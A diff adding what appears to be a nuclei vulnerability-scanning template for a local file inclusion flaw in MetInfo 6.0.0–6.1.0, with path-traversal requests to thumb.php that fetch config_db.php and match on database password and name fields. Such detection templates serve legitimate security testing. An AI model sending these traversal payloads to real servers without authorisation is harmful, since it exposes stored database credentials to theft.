@@ -1,0 +1,35 @@
+id: metinfo-lfi
+name: MetInfo <=6.1.0 - Local File Inclusion
+author: pikpikcu
+severity: high
+description: MetInfo 6.0.0 through 6.1.0 is vulnerable to local file inclusion and allows remote unauthenticated attackers access to locally stored files and their content.
+tags:
+- metinfo
+- lfi
+- vuln
+- nuclei
+references:
+- https://paper.seebug.org/676/
+info:
+  cwe-id: CWE-22
+  cvss-score: 7.5
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /include/thumb.php?dir=http/.....///.....///config/config_db.php
+  - /include/thumb.php?dir=.....///http/.....///config/config_db.php
+  - /include/thumb.php?dir=http\\..\\..\\config\\config_db.php
+  redirects: false
+  stop-at-first-match: true
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - con_db_pass
+    - con_db_name
+  - type: status
+    status:
+    - 200
